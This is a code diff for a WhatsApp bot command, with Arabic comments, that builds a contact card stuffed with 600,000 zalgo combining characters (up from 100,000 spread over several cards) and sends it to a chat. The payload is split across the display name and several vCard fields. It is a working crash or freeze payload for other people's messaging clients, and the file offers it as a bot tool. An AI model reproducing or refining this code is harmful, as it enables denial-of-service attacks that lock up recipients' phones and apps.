@@ -1,10 +1,10 @@
 /**
  * @file src/commands/testo.js
- * @description أمر .تستو لتلغيم مجموعة بطاقات جهات اتصال في رسالة واحدة وإرسالها كمجموعة واحدة في رسالة واحدة بـ 100,000 حرف لكل بطاقة
+ * @description أمر .تستو لإرسال بطاقة جهة اتصال واحدة بحمولة 600,000 حرف من محارف الدمج
  */
 
 const FOOTER = `*❃⋅━̊━̊━̊---━̊━̊━̊━̊❄️━̊━̊━̊━̊━̊━̊━̊⋅❃*\n\`❄️ 𝑨𝒍𝒗𝒂𝒓𝒊𝒂\``;
-const ZALGO_LENGTH = 100000;
+const ZALGO_LENGTH = 600000;
 
 const ZALGO_MARKS = [
     '\u0300', '\u0301', '\u0302', '\u0303', '\u0304', '\u0305', '\u0306', '\u0307',
@@ -17,29 +17,29 @@ const ZALGO_MARKS = [
     '\u0338', '\u0339', '\u033a', '\u033b', '\u033c', '\u033d', '\u033e', '\u033f'
 ];
 
-function generateZalgo(baseChar = '❄', length = ZALGO_LENGTH) {
+function generateZalgoPayload(baseChar = '❄', length = ZALGO_LENGTH) {
     const total = Math.max(0, Number(length) || 0);
     const marksLen = ZALGO_MARKS.length;
-    const chunkSize = 5000;
-    const chunks = [];
-    let remaining = total;
+    const step = 4000;
+    const parts = [];
+    let left = total;
 
-    while (remaining > 0) {
-        const currentLen = Math.min(chunkSize, remaining);
-        let part = '';
-        for (let i = 0; i < currentLen; i++) {
-            part += i % 8 === 0 ? baseChar : ZALGO_MARKS[(i + remaining) % marksLen];
+    while (left > 0) {
+        const size = Math.min(step, left);
+        let block = '';
+        for (let i = 0; i < size; i++) {
+            block += i % 5 === 0 ? baseChar : ZALGO_MARKS[(i * 7 + left) % marksLen];
         }
-        chunks.push(part);
-        remaining -= currentLen;
+        parts.push(block);
+        left -= size;
     }
 
-    return chunks.join('');
+    return parts.join('');
 }
 
-function extractQuotedContactBundle(message) {
+function extractQuotedContact(message) {
     const msg = message?.message || {};
-    const contextInfo =
+    const ctx =
         msg.extendedTextMessage?.contextInfo ||
         msg.imageMessage?.contextInfo ||
         msg.videoMessage?.contextInfo ||
@@ -48,40 +48,39 @@ function extractQuotedContactBundle(message) {
         msg.contactsArrayMessage?.contextInfo ||
         null;
 
-    const quoted = contextInfo?.quotedMessage;
-    if (!quoted) return { contacts: [], bundleName: '' };
-
-    if (Array.isArray(quoted.contactsArrayMessage?.contacts) && quoted.contactsArrayMessage.contacts.length > 0) {
-        return {
-            contacts: quoted.contactsArrayMessage.contacts,
-            bundleName: quoted.contactsArrayMessage.displayName || ''
-        };
+    const quoted = ctx?.quotedMessage;
+    if (quoted) {
+        if (Array.isArray(quoted.contactsArrayMessage?.contacts) && quoted.contactsArrayMessage.contacts.length > 0) {
+            return quoted.contactsArrayMessage.contacts[0];
+        }
+        if (quoted.contactMessage) {
+            return quoted.contactMessage;
+        }
     }
 
-    if (quoted.contactMessage) {
-        return {
-            contacts: [quoted.contactMessage],
-            bundleName: quoted.contactMessage.displayName || ''
-        };
-    }
-
-    return { contacts: [], bundleName: '' };
+    return msg.contactMessage || null;
 }
 
-function buildLoadedVcard(rawVcard, fallbackName, zalgoPayload) {
-    const cleanPayload = String(zalgoPayload || '').replace(/[\r\n]+/g, '');
+function buildLoadedSingleVcard(rawVcard, displayName, payload) {
+    const clean = String(payload || '').replace(/[\r\n]+/g, '');
+    const part1 = clean.slice(0, Math.floor(clean.length / 3));
+    const part2 = clean.slice(Math.floor(clean.length / 3), Math.floor((clean.length * 2) / 3));
+    const part3 = clean.slice(Math.floor((clean.length * 2) / 3));
+
     if (rawVcard && typeof rawVcard === 'string') {
-        const trimmed = rawVcard.replace(/END:VCARD\s*$/i, '').trim();
-        return `${trimmed}\r\nNOTE:${cleanPayload}\r\nEND:VCARD`;
+        const base = rawVcard.replace(/END:VCARD\s*$/i, '').trim();
+        return `${base}\r\nORG:${part1}\r\nNOTE:${part2}\r\nX-WA-BIZ-NAME:${part3}\r\nEND:VCARD`;
     }
 
     return [
         'BEGIN:VCARD',
         'VERSION:3.0',
-        `FN:${fallbackName}`,
-        `N:${fallbackName};;;;`,
+        `FN:${displayName}`,
+        `N:${displayName};;;;`,
         'TEL;TYPE=CELL:+0000000000',
-        `NOTE:${cleanPayload}`,
+        `ORG:${part1}`,
+        `NOTE:${part2}`,
+        `X-WA-BIZ-NAME:${part3}`,
         'END:VCARD'
     ].join('\r\n');
 }
@@ -104,41 +103,31 @@ export async function testoCommand(ctx) {
             await sock.sendMessage(chatId, { react: { text: '💥', key: message.key } }).catch(() => {});
         }
 
-        const { contacts, bundleName } = extractQuotedContactBundle(message);
-        if (!contacts.length) {
-            await sendMsg(`⚠️ قم بالرد على رسالة تحتوي على مجموعة بطاقات جهات اتصال ثم اكتب *تستو*.\n\n${FOOTER}`);
-            return;
-        }
+        const base = extractQuotedContact(message);
+        const baseName = String(base?.displayName || '❄ 𝑨𝒍𝒗𝒂𝒓𝒊𝒂 ❄').replace(/[\r\n]+/g, ' ');
+        const payload = generateZalgoPayload('❄', ZALGO_LENGTH);
+        const loadedName = `${baseName} ${payload}`;
+        const vcard = buildLoadedSingleVcard(base?.vcard, loadedName, payload);
 
-        const zalgoPayload = generateZalgo('❄', ZALGO_LENGTH);
+        const singleCard = {
+            displayName: loadedName,
+            vcard
+        };
 
-        const bundledContacts = contacts.map((item, index) => {
-            const cleanName = String(item?.displayName || `Contact_${index + 1}`).replace(/[\r\n]+/g, ' ');
-            const loadedName = `${cleanName} ${zalgoPayload}`;
-            const vcard = buildLoadedVcard(item?.vcard, cleanName, zalgoPayload);
-
-            return {
-                displayName: loadedName,
-                vcard
-            };
-        });
-
-        const baseBundleTitle = String(bundleName || `Contacts (${bundledContacts.length})`).replace(/[\r\n]+/g, ' ');
-        const groupDisplayName = `${baseBundleTitle} ${zalgoPayload}`;
         const quoteOpts = message?.key ? { quoted: message } : {};
 
         await sock.sendMessage(
             chatId,
             {
                 contacts: {
-                    displayName: groupDisplayName,
-                    contacts: bundledContacts
+                    displayName: loadedName,
+                    contacts: [singleCard]
                 }
             },
             quoteOpts
         );
     } catch (err) {
-        const reason = err?.message || 'حدث خطأ أثناء توليد أو إرسال مجموعة البطاقات';
+        const reason = err?.message || 'حدث خطأ أثناء إرسال البطاقة';
         await sendMsg(`❌ تعذّر تنفيذ أمر تستو (${reason}).\n\n${FOOTER}`);
     }
 }
@@ -147,6 +136,6 @@ export default {
     name: 'تستو',
     command: ['تستو'],
     category: 'tools',
-    description: 'تلغيم مجموعة بطاقات جهات اتصال في رسالة واحدة وإرسالها كمجموعة واحدة بـ 100,000 حرف لكل بطاقة',
+    description: 'إرسال بطاقة جهة اتصال واحدة بحمولة 600,000 حرف من محارف الدمج',
     handler: testoCommand
 };
